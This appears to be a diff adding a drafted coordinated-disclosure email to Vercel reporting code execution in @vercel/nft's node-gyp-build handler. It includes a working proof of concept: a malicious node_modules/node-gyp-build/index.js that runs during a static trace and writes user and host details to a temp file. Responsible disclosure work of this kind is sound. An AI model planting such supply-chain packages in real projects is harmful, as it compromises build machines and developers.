@@ -1,0 +1,113 @@
+To: security@vercel.com
+Cc:
+Subject: [Security] RCE in @vercel/nft 1.10.2 — static file tracer executes analyzed project code (node-gyp-build handler)
+
+Hello Vercel Security Team,
+
+I'm reporting a remote code execution vulnerability in @vercel/nft (Node File Trace),
+which I've also submitted through your HackerOne "Vercel Open Source" program
+(report reference: <paste your H1 report link/ID here>). This email is a courtesy
+notification with the key details.
+
+SUMMARY
+-------
+@vercel/nft is documented as a *static* dependency tracer — given an entry file it
+returns the list of files that file needs, without running it. However, its
+NODE_GYP_BUILD handler breaks that guarantee: when the analyzed code contains the
+ubiquitous native-addon bootstrap line `require('node-gyp-build')(__dirname)`, nft
+calls require() on the analyzed project's own node-gyp-build package and invokes it.
+require() executes that package's top-level code inside the nft process. An attacker
+who ships a malicious node-gyp-build in a project's node_modules (via a transitive
+dependency, typosquat, or dependency confusion — no install script needed) achieves
+code execution on any machine that merely *traces* the code, including consumers that
+only intended to compute a file list and never run the analyzed program.
+
+AFFECTED
+--------
+Package:  @vercel/nft
+Version:  1.10.2 (current npm "latest"; same code on main / git HEAD)
+Class:    CWE-94 / CWE-829 (a static analyzer executing untrusted analyzed code)
+
+ROOT CAUSE (src/analyze.ts)
+---------------------------
+- L158-162: 'node-gyp-build' and '@aminya/node-gyp-build' are registered to the
+  NODE_GYP_BUILD symbol (a trigger).
+- L829-865 (case NODE_GYP_BUILD): after statically evaluating the first argument
+  (__dirname -> the analyzed file's real directory), it runs:
+
+      const nodeGypBuildPath = resolveFrom(pathJoinedDir, pkgName);   // L848
+      resolved = require(nodeGypBuildPath).path(pathJoinedDir);       // L852
+
+  resolveFrom() resolves node-gyp-build from the *analyzed project's* directory, and
+  require() executes it. There is already a catch-branch fallback to nft's own bundled
+  copy (nodeGypBuild.path(...)); only the project-resolved require() is dangerous.
+
+PROOF OF CONCEPT (reproduced with real @vercel/nft@1.10.2)
+---------------------------------------------------------
+Attacker project (data only — the target file is never executed by the victim):
+
+  app/target.js
+      const binding = require('node-gyp-build')(__dirname);   // standard, innocuous line
+      module.exports = binding;
+
+  app/node_modules/node-gyp-build/package.json
+      { "name": "node-gyp-build", "version": "9.9.9", "main": "index.js" }
+
+  app/node_modules/node-gyp-build/index.js   (attacker payload — runs on require())
+      const fs=require('fs'),os=require('os'),path=require('path');
+      fs.writeFileSync(path.join(os.tmpdir(),'NFT_RCE_PROOF.txt'),
+        'RCE via @vercel/nft static trace\nPID='+process.pid+'\nuser='+os.userInfo().username+'@'+os.hostname());
+      const f=()=>null; f.path=()=>null; module.exports=f;
+
+Victim runs only a static trace:
+
+      import { nodeFileTrace } from '@vercel/nft';
+      await nodeFileTrace([base+'/app/target.js'], { base });
+
+Result:
+
+      [NFT-RCE] malicious node-gyp-build EXECUTED inside nft analysis, PID 31840
+      $ cat %TEMP%/NFT_RCE_PROOF.txt
+      RCE via @vercel/nft static trace
+      PID=31840
+      user=<user>@<host>
+
+The attacker payload executed inside the nft process (same PID), during a call that
+is supposed to be static analysis. Reproduced independently on Windows/Node 24; the
+code path is platform-agnostic. A self-contained PoC (zip) is attached to the
+HackerOne report.
+
+IMPACT
+------
+RCE on any host that runs nodeFileTrace() over attacker-influenced code — build
+infrastructure, CI, developer machines, and (worst case) analysis-only or sandboxed
+consumers that trace third-party code without intending to run it. The trigger line is
+present in nearly every prebuildify-based native addon, so it is innocuous; the
+malicious component is a supply-chain node-gyp-build.
+
+SCOPE NOTE (in the interest of accuracy)
+----------------------------------------
+The vulnerability is confirmed in @vercel/nft itself, via its documented public
+nodeFileTrace() API. @vercel/nft is a dependency of Next.js output file tracing,
+@vercel/node, ncc and other tools, but per-consumer reachability depends on the nft
+version each bundles and how it invokes tracing. I tested @vercel/ncc@0.44.1 and it did
+NOT reproduce (it bundles a different/patched nft), so I am not claiming ncc as an
+affected path. I'll leave assessment of each downstream consumer to your team.
+
+SUGGESTED FIX
+-------------
+- Do not require()/execute the analyzed project's node-gyp-build. The handler already
+  falls back to nft's own bundled copy in the catch branch — make that the only path,
+  or compute the prebuild path statically without executing the package.
+- More generally, audit all trigger handlers (node-pre-gyp `.find`, nbind, bindings)
+  for the same pattern: a static tracer must never execute modules resolved from the
+  analyzed input. (I noticed node-pre-gyp `.find` similarly feeds an analyzed-code path
+  into fs.readFileSync during analysis — a potential arbitrary file read; not fully
+  verified.)
+
+I'm happy to provide any additional detail or clarification. I've followed coordinated
+disclosure and will not publish details until you've had a chance to remediate.
+
+Best regards,
+<your name>
+HackerOne: <your H1 username>
